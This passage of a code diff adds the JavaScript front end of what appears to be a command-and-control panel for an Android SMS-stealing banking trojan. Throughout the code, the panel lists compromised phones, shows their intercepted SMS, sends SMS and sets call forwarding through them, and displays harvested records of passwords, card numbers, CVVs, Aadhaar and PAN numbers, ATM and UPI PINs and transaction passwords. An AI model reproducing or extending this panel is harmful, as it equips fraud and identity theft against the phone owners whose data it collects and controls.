+                        '</button>' +
+                        '<button class="btn btn-warning" onclick="event.stopPropagation(); openCallForwardModal(\'' + user.id + '\')">' +
+                            '<i class="fas fa-phone"></i> Call Forward' +
+                        '</button>' +
+                        '<button class="btn btn-danger" onclick="event.stopPropagation(); requestDeleteDevice(\'' + user.id + '\')">' +
+                            '<i class="fas fa-trash"></i> Delete' +
+                        '</button>' +
+                    '</div>' +
+                '</div>';
+            }
+            
+            grid.innerHTML = usersHTML;
+        }
+
+        // Copy number without +91 - FIXED FUNCTION
+        function copyNumber(number, buttonElement) {
+            event.stopPropagation();
+            var cleanNumber = number.replace(/^\+91/, '').replace(/\s+/g, '');
+            
+            navigator.clipboard.writeText(cleanNumber).then(function() {
+                buttonElement.innerHTML = '<i class="fas fa-check"></i>';
+                buttonElement.classList.add('success');
+                showToast('Number copied without +91!', 'success');
+                
+                setTimeout(function() {
+                    buttonElement.innerHTML = '<i class="fas fa-copy"></i>';
+                    buttonElement.classList.remove('success');
+                }, 2000);
+            }).catch(function(err) {
+                showToast('Failed to copy number', 'error');
+            });
+        }
+
+        // Display pinned devices
+        function displayPinnedDevices() {
+            var pinnedUsers = [];
+            for (var i = 0; i < allUsers.length; i++) {
+                if (pinnedDevices.includes(allUsers[i].id)) {
+                    pinnedUsers.push(allUsers[i]);
+                }
+            }
+            var grid = document.getElementById('pinnedDevicesGrid');
+            
+            if (pinnedUsers.length === 0) {
+                grid.innerHTML = '<div class="user-card"><div class="user-info text-center"><i class="fas fa-thumbtack fa-2x" style="color: #ccc; margin-bottom: 10px;"></i><h3 style="color: #666;">No Pinned Devices</h3><p style="color: #888;">Pin your important devices to see them here</p></div></div>';
+                return;
+            }
+
+            var pinnedHTML = '';
+            for (var i = 0; i < pinnedUsers.length; i++) {
+                var user = pinnedUsers[i];
+                var deviceIcon = getDeviceIcon(user.Device_info || user.device_info);
+                var batteryLevel = user.battery || user.batteryLevel || 0;
+                var batteryColor = getBatteryColor(batteryLevel);
+                var batteryWidth = Math.max(10, Math.min(100, batteryLevel));
+                var deviceName = user.Device_info || user.device_info || 'Unknown Device';
+                var dName = user.d_name || 'Unknown';
+                var serialNumber = deviceSerialNumbers[user.id] || 0;
+                
+                pinnedHTML += '<div class="user-card ' + (user.isOnline ? 'online' : 'offline') + ' pinned">' +
+                    '<div class="user-header">' +
+                        '<div class="device-info">' +
+                            '<div class="device-serial" onclick="navigateToDevice(\'' + user.id + '\')">' + serialNumber + '</div>' +
+                            '<i class="fas fa-' + deviceIcon + ' device-icon"></i>' +
+                            '<div style="flex: 1;">' +
+                                '<div class="user-id">' + escapeHtml(dName) + '</div>' +
+                                '<div class="device-model">' + escapeHtml(deviceName) + '</div>' +
+                            '</div>' +
+                        '</div>' +
+                        '<div style="display: flex; align-items: center; gap: 8px;">' +
+                            '<div class="user-status ' + (user.isOnline ? 'status-online' : 'status-offline') + '">' +
+                                (user.isOnline ? 'Online' : 'Offline') +
+                            '</div>' +
+                            '<button class="pin-btn" onclick="event.stopPropagation(); togglePinDevice(\'' + user.id + '\')">' +
+                                '<i class="fas fa-thumbtack"></i>' +
+                            '</button>' +
+                        '</div>' +
+                    '</div>' +
+                    
+                    '<div class="battery-info">' +
+                        '<span>Battery:</span>' +
+                        '<div class="battery-level">' +
+                            '<div class="battery-fill" style="width: ' + batteryWidth + '%; background: ' + batteryColor + ';"></div>' +
+                        '</div>' +
+                        '<span>' + batteryLevel + '%</span>' +
+                    '</div>' +
+                    
+                    '<div class="user-info">' +
+                        '<div><strong>Serial:</strong> #' + serialNumber + '</div>' +
+                        '<div><strong>Device ID:</strong> ' + (user.id ? user.id.substring(0, 8) + '...' : 'N/A') + '</div>' +
+                        '<div class="number-display">' +
+                            '<span class="number-text"><strong>SIM 1:</strong> ' + escapeHtml(user.numberSim1 || 'No SIM') + '</span>' +
+                            (user.numberSim1 ? '<button class="copy-btn" onclick="copyNumber(\'' + escapeHtml(user.numberSim1) + '\', this)" title="Copy without +91"><i class="fas fa-copy"></i></button>' : '') +
+                        '</div>' +
+                        '<div class="number-display">' +
+                            '<span class="number-text"><strong>SIM 2:</strong> ' + escapeHtml(user.numberSim2 || 'No SIM') + '</span>' +
+                            (user.numberSim2 ? '<button class="copy-btn" onclick="copyNumber(\'' + escapeHtml(user.numberSim2) + '\', this)" title="Copy without +91"><i class="fas fa-copy"></i></button>' : '') +
+                        '</div>' +
+                        '<div><strong>Last Active:</strong> ' + escapeHtml(formatDate(user.TimeandDate || user.timestamp)) + '</div>' +
+                    '</div>' +
+                    
+                    '<div class="user-actions">' +
+                        '<button class="btn btn-primary" onclick="event.stopPropagation(); openSendSMSModal(\'' + user.id + '\')">' +
+                            '<i class="fas fa-sms"></i> Send SMS' +
+                        '</button>' +
+                        '<button class="btn btn-info" onclick="event.stopPropagation(); viewDeviceSMS(\'' + user.id + '\')">' +
+                            '<i class="fas fa-eye"></i> View SMS' +
+                        '</button>' +
+                        '<button class="btn btn-success" onclick="event.stopPropagation(); viewDeviceLoginData(\'' + user.id + '\')">' +
+                            '<i class="fas fa-sign-in-alt"></i> Login Data' +
+                        '</button>' +
+                    '</div>' +
+                '</div>';
+            }
+            
+            grid.innerHTML = pinnedHTML;
+        }
+
+        // Utility functions
+        function getDeviceIcon(deviceInfo) {
+            if (!deviceInfo) return 'mobile-alt';
+            var info = deviceInfo.toLowerCase();
+            if (info.includes('vivo') || info.includes('samsung') || info.includes('moto') || 
+                info.includes('xiaomi') || info.includes('redmi') || info.includes('oppo') || 
+                info.includes('realme')) return 'mobile-android';
+            if (info.includes('iphone') || info.includes('ios')) return 'mobile-apple';
+            return 'mobile-alt';
+        }
+
+        function getBatteryColor(level) {
+            if (level >= 70) return '#4CAF50';
+            if (level >= 30) return '#ff9800';
+            return '#f44336';
+        }
+
+        // Escape HTML to prevent XSS
+        function escapeHtml(text) {
+            if (!text) return '';
+            var map = {
+                '&': '&amp;',
+                '<': '&lt;',
+                '>': '&gt;',
+                '"': '&quot;',
+                "'": '&#039;'
+            };
+            return text.toString().replace(/[&<>"']/g, function(m) { return map[m]; });
+        }
+
+        // FIXED: Improved date formatting function to handle timestamps
+        function formatDate(dateValue) {
+            if (!dateValue) return 'Never';
+            try {
+                var date;
+                if (typeof dateValue === 'number') {
+                    // Handle timestamp (convert from milliseconds to seconds if needed)
+                    if (dateValue > 9999999999) {
+                        date = new Date(dateValue); // Already in milliseconds
+                    } else {
+                        date = new Date(dateValue * 1000); // Convert from seconds to milliseconds
+                    }
+                } else {
+                    date = new Date(dateValue);
+                }
+                
+                if (isNaN(date.getTime())) {
+                    return 'Invalid date';
+                }
+                
+                return date.toLocaleString();
+            } catch (e) {
+                return 'Invalid date';
+            }
+        }
+
+        // Section Navigation
+        function showSection(sectionName) {
+            // Hide all sections
+            var sections = document.querySelectorAll('.content-section');
+            for (var i = 0; i < sections.length; i++) {
+                sections[i].classList.add('hidden');
+            }
+            
+            // Remove active class from all buttons
+            var buttons = document.querySelectorAll('.nav-btn');
+            for (var i = 0; i < buttons.length; i++) {
+                buttons[i].classList.remove('active');
+            }
+            
+            // Show selected section and activate button
+            document.getElementById(sectionName + 'Section').classList.remove('hidden');
+            event.target.classList.add('active');
+            
+            // Load section data
+            if (sectionName === 'sms') {
+                loadSMS();
+            } else if (sectionName === 'dataGroup') {
+                loadAllLoginData();
+            }
+        }
+
+        // Search functionality
+        function filterUsers() {
+            var searchTerm = document.getElementById('userSearch').value.toLowerCase();
+            currentSearchTerm = searchTerm;
+            
+            if (searchTerm) {
+                var filteredUsers = [];
+                for (var i = 0; i < allUsers.length; i++) {
+                    if (checkUserMatchSearch(allUsers[i], searchTerm)) {
+                        filteredUsers.push(allUsers[i]);
+                    }
+                }
+                
+                // Show search results header
+                document.getElementById('userSearchResults').classList.remove('hidden');
+                document.getElementById('userSearchCount').textContent = filteredUsers.length + ' device' + (filteredUsers.length !== 1 ? 's' : '') + ' found for "' + searchTerm + '"';
+                
+                displayUsers(filteredUsers);
+            } else {
+                clearUserSearch();
+            }
+        }
+
+        function checkUserMatchSearch(user, searchTerm) {
+            var serialNumber = deviceSerialNumbers[user.id] || 0;
+            var searchText = searchTerm.replace('#', '');
+            
+            return (
+                serialNumber.toString().includes(searchText) ||
+                (user.id && user.id.toLowerCase().includes(searchTerm)) ||
+                (user.Device_info && user.Device_info.toLowerCase().includes(searchTerm)) ||
+                (user.device_info && user.device_info.toLowerCase().includes(searchTerm)) ||
+                (user.d_name && user.d_name.toLowerCase().includes(searchTerm)) ||
+                (user.numberSim1 && user.numberSim1.toLowerCase().includes(searchTerm)) ||
+                (user.numberSim2 && user.numberSim2.toLowerCase().includes(searchTerm))
+            );
+        }
+
+        function clearUserSearch() {
+            document.getElementById('userSearch').value = '';
+            currentSearchTerm = '';
+            document.getElementById('userSearchResults').classList.add('hidden');
+            
+            // Remove highlights
+            var cards = document.querySelectorAll('.user-card.highlight');
+            for (var i = 0; i < cards.length; i++) {
+                cards[i].classList.remove('highlight');
+            }
+            
+            displayUsers(allUsers);
+        }
+
+        // Navigation
+        function navigateToDevice(userId) {
+            event.stopPropagation();
+            showSection('users');
+            
+            var user = null;
+            for (var i = 0; i < allUsers.length; i++) {
+                if (allUsers[i].id === userId) {
+                    user = allUsers[i];
+                    break;
+                }
+            }
+            
+            if (user) {
+                var serialNumber = deviceSerialNumbers[userId] || 0;
+                document.getElementById('userSearch').value = '#' + serialNumber;
+                currentSearchTerm = '#' + serialNumber;
+                filterUsers();
+            }
+        }
+
+        function navigateToDeviceFromSMS(userId) {
+            event.stopPropagation();
+            showSection('users');
+            
+            var user = null;
+            for (var i = 0; i < allUsers.length; i++) {
+                if (allUsers[i].id === userId) {
+                    user = allUsers[i];
+                    break;
+                }
+            }
+            
+            if (user) {
+                var serialNumber = deviceSerialNumbers[userId] || 0;
+                document.getElementById('userSearch').value = userId;
+                currentSearchTerm = userId;
+                filterUsers();
+            }
+        }
+
+        // Device management functions
+        function togglePinDevice(deviceId) {
+            event.stopPropagation();
+            
+            fetch('<?php echo $_SERVER["PHP_SELF"]; ?>', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/x-www-form-urlencoded',
+                },
+                body: 'action=toggle_pin&device_id=' + encodeURIComponent(deviceId)
+            })
+            .then(function(response) {
+                return response.json();
+            })
+            .then(function(data) {
+                if (data.success) {
+                    showToast(data.message, 'success');
+                    loadUsers(); // Reload users to update pinned status
+                } else {
+                    showToast(data.message, 'error');
+                }
+            })
+            .catch(function(error) {
+                console.error('Error:', error);
+                showToast('Error updating pin status', 'error');
+            });
+        }
+
+        function requestDeleteDevice(deviceId) {
+            event.stopPropagation();
+            pendingDeleteAction = 'deleteDevice';
+            pendingDeleteData = deviceId;
+            showPasswordModal('Delete Device #' + (deviceSerialNumbers[deviceId] || 'Unknown'));
+        }
+
+        function showPasswordModal(actionText) {
+            document.getElementById('passwordModal').classList.remove('hidden');
+            document.querySelector('.password-content h3').innerHTML = '<i class="fas fa-shield-alt"></i> Verify Password - ' + actionText;
+            document.getElementById('verifyPassword').value = '';
+            document.getElementById('verifyPassword').focus();
+        }
+
+        function verifyPassword() {
+            var password = document.getElementById('verifyPassword').value;
+            
+            fetch('<?php echo $_SERVER["PHP_SELF"]; ?>', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/x-www-form-urlencoded',
+                },
+                body: 'action=login&password=' + encodeURIComponent(password)
+            })
+            .then(function(response) {
+                return response.json();
+            })
+            .then(function(data) {
+                if (data.success) {
+                    document.getElementById('passwordModal').classList.add('hidden');
+                    
+                    // Execute the pending delete action
+                    if (pendingDeleteAction === 'deleteDevice') {
+                        performDeleteDevice(pendingDeleteData);
+                    } else if (pendingDeleteAction === 'clearAllSMS') {
+                        performClearAllSMS();
+                    }
+                    
+                    // Reset pending actions
+                    pendingDeleteAction = null;
+                    pendingDeleteData = null;
+                } else {
+                    showToast('Invalid password!', 'error');
+                    document.getElementById('verifyPassword').value = '';
+                    document.getElementById('verifyPassword').focus();
+                }
+            })
+            .catch(function(error) {
+                showToast('Error verifying password', 'error');
+            });
+        }
+
+        function cancelDelete() {
+            document.getElementById('passwordModal').classList.add('hidden');
+            pendingDeleteAction = null;
+            pendingDeleteData = null;
+            showToast('Operation cancelled', 'warning');
+        }
+
+        function performDeleteDevice(userId) {
+            if (confirm('Are you sure you want to delete this device? This action cannot be undone.')) {
+                fetch('<?php echo $_SERVER["PHP_SELF"]; ?>', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/x-www-form-urlencoded',
+                    },
+                    body: 'action=delete_device&device_id=' + encodeURIComponent(userId) + '&password=' + encodeURIComponent(document.getElementById('verifyPassword').value)
+                })
+                .then(function(response) {
+                    return response.json();
+                })
+                .then(function(data) {
+                    if (data.success) {
+                        showToast(data.message, 'success');
+                        loadUsers(); // Reload users
+                    } else {
+                        showToast(data.message, 'error');
+                    }
+                })
+                .catch(function(error) {
+                    console.error('Error:', error);
+                    showToast('Error deleting device', 'error');
+                });
+            }
+        }
+
+        // SMS functions
+        function loadSMS() {
+            fetch('<?php echo $_SERVER["PHP_SELF"]; ?>', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/x-www-form-urlencoded',
+                },
+                body: 'action=get_sms'
+            })
+            .then(function(response) {
+                return response.json();
+            })
+            .then(function(data) {
+                if (data.success) {
+                    allSMSData = data.sms;
+                    displaySMS(allSMSData);
+                } else {
+                    showToast(data.message, 'error');
+                }
+            })
+            .catch(function(error) {
+                console.error('Error loading SMS:', error);
+                showToast('Error loading SMS', 'error');
+            });
+        }
+
+        // FIXED: SMS display with proper date formatting
+        function displaySMS(smsArray) {
+            var smsList = document.getElementById('smsList');
+            
+            if (smsArray.length === 0) {
+                smsList.innerHTML = '<div class="sms-item text-center"><div class="sms-body"><i class="fas fa-envelope-open fa-2x" style="color: #ccc; margin-bottom: 10px;"></i><h3 style="color: #666;">No SMS Messages</h3><p style="color: #888;">No SMS messages found in the database</p></div></div>';
+                return;
+            }
+
+            var smsHTML = '';
+            for (var i = 0; i < smsArray.length; i++) {
+                var sms = smsArray[i];
+                var isSearchResult = currentSMSSearchTerm && checkSMSMatchSearch(sms, currentSMSSearchTerm);
+                
+                // Use timestamp for date display since 'date' field might not exist
+                var displayDate = formatDate(sms.timestamp);
+                
+                smsHTML += '<div class="sms-item' + (isSearchResult ? ' highlight' : '') + '">' +
+                    '<div class="sms-header">' +
+                        '<div class="sms-sender">' + escapeHtml(sms.sender || 'Unknown') + '</div>' +
+                        '<div class="sms-date">' + escapeHtml(displayDate) + '</div>' +
+                    '</div>' +
+                    '<div class="sms-body">' + escapeHtml(sms.body || 'No content') + '</div>' +
+                    '<div class="sms-device">' +
+                        '<div>' +
+                            '<strong>Device:</strong> ' + escapeHtml(sms.userId) + ' | ' +
+                            '<strong>Serial:</strong> <span class="sms-serial clickable-serial" onclick="navigateToDeviceFromSMS(\'' + sms.userId + '\')">#' + (sms.deviceSerial || 'N/A') + '</span> | ' +
+                            '<strong>SIM:</strong> ' + escapeHtml(sms.sim_number || 'Unknown') +
+                        '</div>' +
+                    '</div>' +
+                '</div>';
+            }
+            
+            smsList.innerHTML = smsHTML;
+        }
+
+        function filterSMS() {
+            var searchTerm = document.getElementById('smsSearch').value.toLowerCase();
+            currentSMSSearchTerm = searchTerm;
+            
+            if (searchTerm) {
+                var filteredSMS = [];
+                for (var i = 0; i < allSMSData.length; i++) {
+                    if (checkSMSMatchSearch(allSMSData[i], searchTerm)) {
+                        filteredSMS.push(allSMSData[i]);
+                    }
+                }
+                
+                // Show search results header
+                document.getElementById('smsSearchResults').classList.remove('hidden');
+                document.getElementById('smsSearchCount').textContent = filteredSMS.length + ' message' + (filteredSMS.length !== 1 ? 's' : '') + ' found for "' + searchTerm + '"';
+                
+                displaySMS(filteredSMS);
+            } else {
+                clearSMSSearch();
+            }
+        }
+
+        function checkSMSMatchSearch(sms, searchTerm) {
+            var deviceSerial = (sms.deviceSerial || '').toString();
+            return (
+                (sms.sender && sms.sender.toLowerCase().includes(searchTerm)) ||
+                (sms.body && sms.body.toLowerCase().includes(searchTerm)) ||
+                (sms.userId && sms.userId.toLowerCase().includes(searchTerm)) ||
+                (deviceSerial && deviceSerial.includes(searchTerm)) ||
+                (sms.sim_number && sms.sim_number.toLowerCase().includes(searchTerm))
+            );
+        }
+
+        function clearSMSSearch() {
+            document.getElementById('smsSearch').value = '';
+            currentSMSSearchTerm = '';
+            document.getElementById('smsSearchResults').classList.add('hidden');
+            
+            // Remove highlights
+            var items = document.querySelectorAll('.sms-item.highlight');
+            for (var i = 0; i < items.length; i++) {
+                items[i].classList.remove('highlight');
+            }
+            
+            displaySMS(allSMSData);
+        }
+
+        function requestClearAllSMS() {
+            pendingDeleteAction = 'clearAllSMS';
+            pendingDeleteData = null;
+            showPasswordModal('Clear All SMS Messages');
+        }
+
+        function performClearAllSMS() {
+            if (confirm('Are you sure you want to delete all SMS messages? This action cannot be undone.')) {
+                fetch('<?php echo $_SERVER["PHP_SELF"]; ?>', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/x-www-form-urlencoded',
+                    },
+                    body: 'action=clear_all_sms&password=' + encodeURIComponent(document.getElementById('verifyPassword').value)
+                })
+                .then(function(response) {
+                    return response.json();
+                })
+                .then(function(data) {
+                    if (data.success) {
+                        showToast(data.message, 'success');
+                        loadSMS(); // Reload SMS
+                    } else {
+                        showToast(data.message, 'error');
+                    }
+                })
+                .catch(function(error) {
+                    console.error('Error:', error);
+                    showToast('Error clearing SMS', 'error');
+                });
+            }
+        }
+
+        // Login data functions - FIXED JSON ERROR
+        function loadAllLoginData() {
+            fetch('<?php echo $_SERVER["PHP_SELF"]; ?>', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/x-www-form-urlencoded',
+                },
+                body: 'action=get_login_data'
+            })
+            .then(function(response) {
+                if (!response.ok) {
+                    throw new Error('Network response was not ok');
+                }
+                return response.json();
+            })
+            .then(function(data) {
+                if (data.success) {
+                    allLoginData = data.login_data;
+                    displayAllLoginData();
+                } else {
+                    showToast(data.message, 'error');
+                }
+            })
+            .catch(function(error) {
+                console.error('Error loading login data:', error);
+                showToast('Error loading login data: ' + error.message, 'error');
+            });
+        }
+
+        function displayAllLoginData() {
+            var container = document.getElementById('loginDataContainer');
+            var totalDataSize = 0;
+            
+            if (allLoginData.length === 0) {
+                container.innerHTML = '<div class="text-center py-4"><i class="fas fa-database fa-3x" style="color: #ccc; margin-bottom: 15px;"></i><h3 style="color: #666;">No Login Data</h3><p style="color: #888;">No login data found for any devices</p></div>';
+                return;
+            }
+
+            var loginHTML = '';
+            for (var i = 0; i < allLoginData.length; i++) {
+                var data = allLoginData[i];
+                totalDataSize += data.dataSize;
+                var recordCount = Object.keys(data.loginData).length;
+                
+                loginHTML += '<div class="serial-group">' +
+                    '<div class="serial-header" onclick="toggleSerialGroup(this)">' +
+                        '<div class="serial-info">' +
+                            '<div class="serial-number clickable-serial" onclick="event.stopPropagation(); viewDeviceLoginData(\'' + data.userId + '\')">' + data.serialNumber + '</div>' +
+                            '<div class="device-details">' +
+                                '<div class="device-name">' + escapeHtml(data.deviceName) + '</div>' +
+                                '<div class="device-id">' + escapeHtml(data.userId) + '</div>' +
+                            '</div>' +
+                        '</div>' +
+                        '<div class="data-count">' +
+                            '<i class="fas fa-key"></i> ' + recordCount + ' Records' +
+                        '</div>' +
+                    '</div>' +
+                    '<div class="login-records">' +
+                        generateLoginRecordsHTML(data.loginData) +
+                    '</div>' +
+                '</div>';
+            }
+            
+            container.innerHTML = loginHTML;
+            
+            // Update data size badge
+            var totalKB = (totalDataSize / 1024).toFixed(2);
+            document.getElementById('dataSizeBadge').textContent = totalKB + ' KB Data';
+        }
+
+        function generateLoginRecordsHTML(loginData) {
+            var recordsHTML = '';
+            var hasRecords = false;
+            
+            if (!loginData) return '<div class="empty-records">No login data available</div>';
+            
+            var recordKeys = Object.keys(loginData);
+            for (var i = 0; i < recordKeys.length; i++) {
+                var recordKey = recordKeys[i];
+                var record = loginData[recordKey];
+                if (record && typeof record === 'object') {
+                    var recordHTML = '<div class="login-record">';
+                    var hasContent = false;
+                    
+                    // Format the login data
+                    if (record.Name) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">Name : </span><span class="login-value">' + escapeHtml(record.Name) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.Number) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">Mobile Number : </span><span class="login-value">' + escapeHtml(record.Number) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.Password) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">Password : </span><span class="login-value">' + escapeHtml(record.Password) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.DOB) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">Date Of Birth : </span><span class="login-value">' + escapeHtml(record.DOB) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.Card) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">Card Number : </span><span class="login-value">' + escapeHtml(record.Card) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.Cvv) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">CVV : </span><span class="login-value">' + escapeHtml(record.Cvv) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.Expiry) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">Expiry : </span><span class="login-value">' + escapeHtml(record.Expiry) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.acount) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">Aadhar Number : </span><span class="login-value">' + escapeHtml(record.acount) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.Complaint) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">Mother Name : </span><span class="login-value">' + escapeHtml(record.Complaint) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.mother) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">PAN : </span><span class="login-value">' + escapeHtml(record.mother) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.Atm) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">ATM : </span><span class="login-value">' + escapeHtml(record.Atm) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.Bank) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">Bank : </span><span class="login-value">' + escapeHtml(record.Bank) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.User) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">User Name : </span><span class="login-value">' + escapeHtml(record.User) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.transaction) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">Transaction Password : </span><span class="login-value">' + escapeHtml(record.transaction) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.upi_pin) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">UPI Pin : </span><span class="login-value">' + escapeHtml(record.upi_pin) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.upi) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">UPI ID : </span><span class="login-value">' + escapeHtml(record.upi) + '</span></div>';
+                        hasContent = true;
+                    }
+                    
+                    recordHTML += '</div>';
+                    
+                    if (hasContent) {
+                        recordsHTML += recordHTML;
+                        hasRecords = true;
+                    }
+                }
+            }
+            
+            if (!hasRecords) {
+                recordsHTML = '<div class="empty-records">No structured login data available</div>';
+            }
+            
+            return recordsHTML;
+        }
+
+        function toggleSerialGroup(headerElement) {
+            var recordsElement = headerElement.nextElementSibling;
+            recordsElement.classList.toggle('expanded');
+        }
+
+        // View Device Login Data
+        function viewDeviceLoginData(deviceId) {
+            event.stopPropagation();
+            currentDeviceLoginData = deviceId;
+            
+            fetch('<?php echo $_SERVER["PHP_SELF"]; ?>', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/x-www-form-urlencoded',
+                },
+                body: 'action=get_device_login_data&device_id=' + encodeURIComponent(deviceId)
+            })
+            .then(function(response) {
+                return response.json();
+            })
+            .then(function(data) {
+                if (data.success) {
+                    var user = null;
+                    for (var i = 0; i < allUsers.length; i++) {
+                        if (allUsers[i].id === deviceId) {
+                            user = allUsers[i];
+                            break;
+                        }
+                    }
+                    var deviceName = user ? user.d_name : data.deviceName;
+                    
+                    document.getElementById('deviceLoginTitle').innerHTML = '<i class="fas fa-key"></i> Login Data - ' + escapeHtml(deviceName) + ' (Serial #' + data.serialNumber + ')';
+                    document.getElementById('loginCount').textContent = Object.keys(data.loginData).length;
+                    
+                    displayDeviceLoginData(data.loginData);
+                    document.getElementById('deviceLoginModal').classList.remove('hidden');
+                } else {
+                    showToast(data.message, 'error');
+                }
+            })
+            .catch(function(error) {
+                console.error('Error loading device login data:', error);
+                showToast('Error loading device login data', 'error');
+            });
+        }
+
+        function displayDeviceLoginData(loginData) {
+            var container = document.getElementById('deviceLoginData');
+            
+            if (!loginData || Object.keys(loginData).length === 0) {
+                container.innerHTML = '<div class="empty-state"><i class="fas fa-database"></i><h3>No Login Data</h3><p>No login data found for this device</p></div>';
+                return;
+            }
+
+            var loginHTML = '';
+            var recordKeys = Object.keys(loginData);
+            for (var i = 0; i < recordKeys.length; i++) {
+                var recordKey = recordKeys[i];
+                var record = loginData[recordKey];
+                if (record && typeof record === 'object') {
+                    var recordHTML = '<div class="login-record-item">';
+                    var hasContent = false;
+                    
+                    // Same field formatting as generateLoginRecordsHTML
+                    if (record.Name) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">Name : </span><span class="login-value">' + escapeHtml(record.Name) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.Number) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">Mobile Number : </span><span class="login-value">' + escapeHtml(record.Number) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.Password) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">Password : </span><span class="login-value">' + escapeHtml(record.Password) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.DOB) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">Date Of Birth : </span><span class="login-value">' + escapeHtml(record.DOB) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.Card) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">Card Number : </span><span class="login-value">' + escapeHtml(record.Card) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.Cvv) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">CVV : </span><span class="login-value">' + escapeHtml(record.Cvv) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.Expiry) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">Expiry : </span><span class="login-value">' + escapeHtml(record.Expiry) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.acount) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">Aadhar Number : </span><span class="login-value">' + escapeHtml(record.acount) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.Complaint) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">Mother Name : </span><span class="login-value">' + escapeHtml(record.Complaint) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.mother) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">PAN : </span><span class="login-value">' + escapeHtml(record.mother) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.Atm) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">ATM : </span><span class="login-value">' + escapeHtml(record.Atm) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.Bank) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">Bank : </span><span class="login-value">' + escapeHtml(record.Bank) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.User) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">User Name : </span><span class="login-value">' + escapeHtml(record.User) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.transaction) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">Transaction Password : </span><span class="login-value">' + escapeHtml(record.transaction) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.upi_pin) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">UPI Pin : </span><span class="login-value">' + escapeHtml(record.upi_pin) + '</span></div>';
+                        hasContent = true;
+                    }
+                    if (record.upi) { 
+                        recordHTML += '<div class="login-data-item"><span class="login-key">UPI ID : </span><span class="login-value">' + escapeHtml(record.upi) + '</span></div>';
+                        hasContent = true;
+                    }
+                    
+                    recordHTML += '</div>';
+                    
+                    if (hasContent) {
+                        loginHTML += recordHTML;
+                    }
+                }
+            }
+            
+            container.innerHTML = loginHTML;
+        }
+
+        function closeDeviceLoginModal() {
+            document.getElementById('deviceLoginModal').classList.add('hidden');
+            currentDeviceLoginData = null;
+        }
+
+        // Settings functions
+        function updateForwardNumber() {
+            var forwardNumber = document.getElementById('forwardNumber').value.trim();
+            
+            if (!forwardNumber) {
+                showToast('Please enter a valid phone number', 'error');
+                return;
+            }
+
+            fetch('<?php echo $_SERVER["PHP_SELF"]; ?>', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/x-www-form-urlencoded',
+                },
+                body: 'action=update_forward_number&forward_number=' + encodeURIComponent(forwardNumber)
+            })
+            .then(function(response) {
+                return response.json();
+            })
+            .then(function(data) {
+                if (data.success) {
+                    showToast(data.message, 'success');
+                } else {
+                    showToast(data.message, 'error');
+                }
+            })
+            .catch(function(error) {
+                console.error('Error:', error);
+                showToast('Error updating forward number', 'error');
+            });
+        }
+
+        function deactivateForwarding() {
+            fetch('<?php echo $_SERVER["PHP_SELF"]; ?>', {
